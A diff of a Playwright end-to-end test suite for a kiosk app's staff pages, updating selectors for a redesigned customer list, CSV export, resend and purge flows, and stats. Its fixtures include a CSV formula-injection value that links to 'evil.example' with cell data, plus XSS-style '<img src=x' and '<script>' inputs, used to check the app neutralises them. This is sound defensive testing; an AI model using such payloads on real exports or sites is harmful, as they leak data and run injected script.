@@ -2,7 +2,7 @@ import { test, expect, type Page } from "@playwright/test";
 import fs from "node:fs";
 import { MockBackend, seedTables, type Row } from "./support/mock-backend";
 import { appErrors, attractCta, boot, BROKEN_TEXT, labelRe, T, tapToStart } from "./support/kiosk";
-import { sampleSessions, signInAs } from "./support/staff";
+import { choose, openPlace, sampleSessions, signInAs } from "./support/staff";
 
 // The staff areas against a backend with MORE data than one request can carry (PostgREST answers
 // at most 1000 rows) and with customer-supplied text that tries to be clever. Signed in as each
@@ -28,7 +28,7 @@ function expected(rows: Row[], now = Date.now()) {
 async function openManager(page: Page, backend: MockBackend, role: "manager" | "consulente_responsabile" = "manager", store: string | null = null) {
   await signInAs(page, backend, role, store);
   const booted = await boot(page, { backend, storeId: store ?? "milano", path: "/manager" });
-  await expect(page.getByRole("button", { name: /Sessions & Codes/ })).toBeVisible({ timeout: T(20_000) });
+  await expect(page.getByRole("button", { name: "Customers", exact: true })).toBeVisible({ timeout: T(20_000) });
   return booted;
 }
 
@@ -124,24 +124,30 @@ test.describe("manager · sessions", () => {
     const exp = expected(rows);
     const backend = withSessions(rows);
     const { errors } = await openManager(page, backend);
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
+    await openPlace(page, "Customers");
 
-    await expect(page.getByRole("button", { name: `All (${exp.all})` })).toBeVisible({ timeout: T(20_000) });
-    await expect(page.getByRole("button", { name: `Sent (${exp.sent})` })).toBeVisible();
-    await expect(page.getByRole("button", { name: `Processing (${exp.processing})` })).toBeVisible();
-    await expect(page.getByRole("button", { name: `No email (${exp.noEmail})` })).toBeVisible();
-    await expect(page.getByRole("button", { name: `Failed (${exp.failed})` })).toBeVisible();
-    await expect(page.getByText(`${exp.all} sessions · page 1 of ${Math.ceil(exp.all / 20)}`)).toBeVisible();
+    await expect(page.getByText(`${exp.all} sign-ups in all stores.`)).toBeVisible({ timeout: T(20_000) });
+    await expect(page.getByText(`1–20 of ${exp.all}`)).toBeVisible();
+    await page.getByRole("button", { name: "Filter" }).click();
+    const status = (word: string, n: number) => page.getByRole("radio", { name: `${word} ${n}`, exact: true });
+    await expect(status("All", exp.all)).toBeVisible();
+    await expect(status("E-mail sent", exp.sent)).toBeVisible();
+    await expect(status("Being sent now", exp.processing)).toBeVisible();
+    await expect(status("Not sent, code ready", exp.noEmail)).toBeVisible();
+    await expect(status("Not sent, no code", exp.failed)).toBeVisible();
 
     // the KPIs were read in pages of 1000: three requests for 2500 rows
     const kpiReads = backend.calls("/rest/v1/quiz_sessions", "GET").filter((r) => r.query.includes("select=id%2Cemail_sent"));
     expect(kpiReads.length).toBeGreaterThanOrEqual(3);
 
-    // "Failed" is a database filter: the pager and the total follow it, whichever page the rows were on
-    await page.getByRole("button", { name: `Failed (${exp.failed})` }).click();
-    await expect(page.getByText(`${exp.failed} sessions · filter: failed · page 1 of ${Math.ceil(exp.failed / 20)}`)).toBeVisible({ timeout: T(15_000) });
-    await expect(page.getByText("FAILED").first()).toBeVisible();
-    await expect(page.getByText("SENT", { exact: true })).toHaveCount(0);
+    // "Not sent, no code" is a database filter: the pager and the total follow it, whichever page the rows were on
+    await status("Not sent, no code", exp.failed).click();
+    await page.getByRole("button", { name: "Done" }).click();
+    await expect(page.getByText("Only: Not sent, no code")).toBeVisible();
+    await expect(page.getByText(`1–20 of ${exp.failed}`)).toBeVisible({ timeout: T(15_000) });
+    const states = page.locator("main .s-end-col .s-state");
+    await expect(states.first()).toHaveText("No code");
+    await expect(states.filter({ hasNotText: "No code" })).toHaveCount(0);
 
     expect(BROKEN_TEXT.test(await page.locator("body").innerText())).toBe(false);
     expect(appErrors(errors)).toEqual([]);
@@ -153,10 +159,10 @@ test.describe("manager · sessions", () => {
     Object.assign(rows[5], { nome: '=HYPERLINK("http://evil.example/?"&A2,"click")', cognome: "+SUM(1)", product_name: "@cmd" });
     const backend = withSessions(rows);
     await openManager(page, backend);
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
-    await expect(page.getByRole("button", { name: `All (${N})` })).toBeVisible({ timeout: T(20_000) });
+    await openPlace(page, "Customers");
+    await expect(page.getByText(`${N} sign-ups in all stores.`)).toBeVisible({ timeout: T(20_000) });
 
-    const [download] = await Promise.all([page.waitForEvent("download"), page.getByRole("button", { name: "Export CSV" }).click()]);
+    const [download] = await Promise.all([page.waitForEvent("download"), choose(page, "More about the customers", /Export/)]);
     const csv = fs.readFileSync(await download.path(), "utf8").replace(/^\uFEFF/, "");
     const lines = csv.split("\r\n");
     expect(lines).toHaveLength(N + 1); // header + every lead — not the first 1000
@@ -168,8 +174,8 @@ test.describe("manager · sessions", () => {
   test("searching for text full of query syntax does not break the list", async ({ page }) => {
     const backend = withSessions(sampleSessions(60));
     await openManager(page, backend);
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
-    const search = page.getByPlaceholder(/search/i).first();
+    await openPlace(page, "Customers");
+    const search = page.getByRole("searchbox", { name: "Code, name or e-mail" });
     await expect(search).toBeVisible({ timeout: T(15_000) });
     await search.fill('Smith (Jr), "x"%_');
     // the filter that reaches the database: four conditions, each value inside its own quotes
@@ -212,17 +218,26 @@ test.describe("manager · sessions", () => {
       return "queued";
     });
     await openManager(page, backend);
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
-    const resend = page.getByRole("button", { name: "Resend e-mail" });
-    await expect(resend).toHaveCount(2, { timeout: T(15_000) }); // not for the old one, nor for the one already sent
-    await expect(page.getByText("valid", { exact: true })).toHaveCount(2); // leads 2 and 4
-
-    await resend.first().click();
-    await expect(page.getByRole("button", { name: "Sending…" })).toBeVisible();
-    await expect(page.getByText("E-mail sent to lead1@example.com.")).toBeVisible({ timeout: T(15_000) });
-    await expect(page.getByText("SUP-0000000110")).toBeVisible({ timeout: T(10_000) });
+    await openPlace(page, "Customers");
+    const resend = page.getByRole("button", { name: "Send the e-mail again" }), ticket = page.getByRole("region", { name: "Code" });
+    const openLead = async (n: number, state: string) => { await page.getByRole("button", { name: new RegExp(`Lead${n} Test`) }).click(); await expect(ticket.getByRole("status")).toContainText(state); };
+    await openLead(3, "No code"); // too old: no second e-mail, and it says why
+    await expect(resend).toHaveCount(0);
+    await expect(ticket.getByText(/Too late to send it again/)).toBeVisible();
+    await openLead(4, "Valid"); // sent already
+    await expect(resend).toHaveCount(0);
+    await openLead(2, "Valid");
     await expect(resend).toHaveCount(1);
 
+    await openLead(1, "No code yet");
+    await resend.click();
+    await expect(page.getByRole("button", { name: "Sending…" })).toBeVisible();
+    await expect(page.getByText("E-mail sent to lead1@example.com.")).toBeVisible({ timeout: T(15_000) });
+    await expect(ticket.getByText("SUP-0000000110")).toBeVisible({ timeout: T(10_000) }); // the open ticket has the new code
+    await expect(ticket.getByRole("status")).toContainText("Valid");
+    await expect(resend).toHaveCount(0);
+
+    await openLead(2, "Valid");
     await resend.click();
     await expect(page.getByText(/got another e-mail less than an hour ago/)).toBeVisible({ timeout: T(10_000) });
     expect(backend.calls("rpc/resend_session_email").map((r) => r.body)).toEqual([{ p_session_id: rows[0].id }, { p_session_id: rows[1].id }]);
@@ -234,27 +249,35 @@ test.describe("manager · sessions", () => {
     const backend = withSessions(rows);
     backend.rpc.set("purge_sessions_older_than", () => 7);
     await openManager(page, backend, "consulente_responsabile", "milano");
-    await expect(page.getByRole("button", { name: /Management/ })).toHaveCount(0); // no Management tab for this role
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
-    await expect(page.getByRole("button", { name: /^All \(/ })).toBeVisible({ timeout: T(20_000) });
+    // no part in what belongs to every store: no More, no questions, e-mail or staff — nor by typing the address
+    await expect(page.getByRole("navigation", { name: "Places" }).first().getByRole("button")).toHaveText(["Products", "Customers", "Stats", "Guides", "History"]);
+    await openPlace(page, "Customers");
+    await expect(page.getByRole("heading", { name: "Customers in Milano" })).toBeVisible();
+    await expect(page.getByText(/^\d+ sign-ups\./)).toBeVisible({ timeout: T(20_000) });
     for (const r of backend.calls("/rest/v1/quiz_sessions", "GET")) {
       expect(decodeURIComponent(r.query), `${r.query}`).toContain("store_id=eq.milano");
     }
-    await page.getByRole("button", { name: /Delete > 7d old/ }).click();
-    await page.getByRole("button", { name: /^Delete|Confirm/i }).last().click();
+    await choose(page, "More about the customers", /Delete old sign-ups/);
+    await expect(page.getByRole("alertdialog")).toContainText("Milano");
+    await page.getByRole("button", { name: "Cancel" }).click(); // Cancel deletes nothing
+    await expect(page.getByRole("alertdialog")).toHaveCount(0);
+    expect(backend.calls("rpc/purge_sessions_older_than")).toHaveLength(0);
+    await choose(page, "More about the customers", /Delete old sign-ups/);
+    await page.getByRole("button", { name: "Delete", exact: true }).click();
     await expect.poll(() => backend.calls("rpc/purge_sessions_older_than").length, { timeout: T(10_000) }).toBe(1);
     expect(backend.calls("rpc/purge_sessions_older_than")[0].body).toEqual({ p_days: 7, p_store_id: "milano" });
   });
 
-  test("a failing purge says so instead of announcing '0 sessions deleted'", async ({ page }) => {
+  test("a failing purge says so instead of announcing '0 sign-ups deleted'", async ({ page }) => {
     const backend = withSessions(sampleSessions(100));
     backend.fail("rpc/purge_sessions_older_than", { kind: "status", status: 403, body: { code: "42501", message: "forbidden: caller is not a manager" } });
     await openManager(page, backend);
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
-    await page.getByRole("button", { name: /Delete > 7d old/ }).click();
-    await page.getByRole("button", { name: /^Delete|Confirm/i }).last().click();
-    await expect(page.getByText(/Could not delete the old sessions/)).toBeVisible({ timeout: T(10_000) });
-    await expect(page.getByText(/sessions deleted successfully/)).toHaveCount(0);
+    await openPlace(page, "Customers");
+    await choose(page, "More about the customers", /Delete old sign-ups/);
+    await expect(page.getByRole("alertdialog")).toContainText("in all stores");
+    await page.getByRole("button", { name: "Delete", exact: true }).click();
+    await expect(page.getByText(/Could not delete the old sign-ups/)).toBeVisible({ timeout: T(10_000) });
+    await expect(page.getByText(/sign-ups deleted/)).toHaveCount(0);
   });
 });
 
@@ -262,7 +285,8 @@ test.describe("manager · product photos", () => {
   // the pictures ARE re-encoded by a real browser here: the unit tests can only stub the canvas
   test("a cut-out stays transparent and is trimmed; a photo with a background stays a JPEG", async ({ page }) => {
     await openManager(page, new MockBackend());
-    const input = page.locator('input[type="file"][accept="image/*"]').first(); // the page's first file field takes the price CSV
+    await page.locator('[data-product="aurae-pulse-pro"] .s-open').click({ timeout: T(20_000) });
+    const input = page.locator('input[type="file"][accept="image/*"]');
     await expect(input).toBeAttached({ timeout: T(20_000) }); // the catalogue is in: no request is left waiting for an answer
     // Playwright's WebKit cannot open a blob: picture while requests are intercepted (Safari can): from here on the page answers itself
     await page.context().unrouteAll({ behavior: "ignoreErrors" });
@@ -323,17 +347,16 @@ test.describe("stats", () => {
     ];
     backend.tables.quiz_funnel_events = [...events("milano", 5, 4, 3), ...events("lisboa", 5, 4, 1)];
     await signInAs(page, backend, "manager");
-    const { errors } = await boot(page, { backend, path: "/stats" });
+    const { errors } = await boot(page, { backend, path: "/stats?period=all" });
 
-    await expect(page.getByText("TOTAL SESSIONS")).toBeVisible({ timeout: T(20_000) });
-    await expect(page.getByText(String(N), { exact: true }).first()).toBeVisible();
-    await expect(page.getByText("Claim rate", { exact: true })).toBeVisible();
-    await expect(page.getByText("4 / 8")).toBeVisible(); // every store: 4 claimed of 8 results shown
+    const total = page.locator(".s-answer .s-big");
+    await expect(total).toHaveText(String(N), { timeout: T(20_000) });
+    await expect(page.getByText("4 of 8")).toBeVisible(); // every store: 4 claimed of 8 results shown
 
     // pick one store: the sessions AND the funnel follow it
-    await page.getByRole("button", { name: "Filter" }).first().click();
-    await page.getByRole("button", { name: "Milano", exact: true }).click();
-    await expect(page.getByText("3 / 4")).toBeVisible({ timeout: T(10_000) });
+    await choose(page, "All stores: choose the store", "Milano");
+    await expect(page.getByText("3 of 4")).toBeVisible({ timeout: T(10_000) });
+    await expect(total).toHaveText(String(rows.filter((r) => r.store_id === "milano").length));
     const funnelReads = backend.calls("/rest/v1/quiz_funnel_events").filter((r) => r.query.includes("store_id=eq.milano"));
     expect(funnelReads.length).toBeGreaterThanOrEqual(3);
     expect(BROKEN_TEXT.test(await page.locator("body").innerText())).toBe(false);
@@ -343,10 +366,9 @@ test.describe("stats", () => {
   test("a store that has 1,200 sessions is charted completely (50 000-row cap not reached, no warning)", async ({ page }) => {
     const backend = withSessions(sampleSessions(1200));
     await signInAs(page, backend, "manager");
-    await boot(page, { backend, path: "/stats" });
-    await expect(page.getByText("TOTAL SESSIONS")).toBeVisible({ timeout: T(20_000) });
-    await expect(page.getByText("1200", { exact: true }).first()).toBeVisible();
-    await expect(page.getByText(/More sessions exist than can be charted/)).toHaveCount(0);
+    await boot(page, { backend, path: "/stats?period=all" });
+    await expect(page.locator(".s-answer .s-big")).toHaveText("1200", { timeout: T(20_000) });
+    await expect(page.getByText(/More sign-ups exist than can be counted/)).toHaveCount(0);
   });
 });
 
@@ -369,11 +391,19 @@ test.describe("every staff area survives hostile and missing data", () => {
     Object.assign(rows[4], { nome: "😀🎉", cognome: "\u202eRTL\u202c", email: "weird+tag@sub.example.co.uk" });
     const backend = withSessions(rows);
     await openManager(page, backend);
-    await page.getByRole("button", { name: /Sessions & Codes/ }).click();
-    await expect(page.getByText("lead2@example.com")).toBeVisible({ timeout: T(20_000) });
+    await openPlace(page, "Customers");
+    await expect(page.getByText("lead1@example.com")).toBeVisible({ timeout: T(20_000) }); // no name: the address stands for it
+    await page.getByRole("button", { name: new RegExp("N".repeat(100)) }).click();
+    await expect(page.getByRole("region", { name: "Code" }).getByText("lead2@example.com")).toBeVisible();
+    await page.getByRole("button", { name: /<img src=x/ }).click();
+    await expect(page.getByRole("region", { name: "Code" }).getByText("<script>", { exact: false })).toBeVisible();
+    expect(await page.evaluate(() => document.documentElement.scrollWidth - innerWidth)).toBeLessThanOrEqual(0);
     expect(await page.evaluate(() => (window as unknown as { __pwned?: number }).__pwned)).toBeUndefined();
     await page.goto("/stats", { waitUntil: "domcontentloaded" });
-    await expect(page.getByText("TOTAL SESSIONS")).toBeVisible({ timeout: T(20_000) });
+    await expect(page.locator(".s-answer .s-big")).toBeVisible({ timeout: T(20_000) });
+    expect(await page.evaluate(() => (window as unknown as { __pwned?: number }).__pwned)).toBeUndefined();
+    await page.getByRole("button", { name: /^See all/ }).click(); // …and the list of people behind the numbers
+    await expect(page.getByText("lead2@example.com")).toBeVisible();
     expect(await page.evaluate(() => (window as unknown as { __pwned?: number }).__pwned)).toBeUndefined();
     await expect(page.getByTestId("error-boundary")).toHaveCount(0);
   });
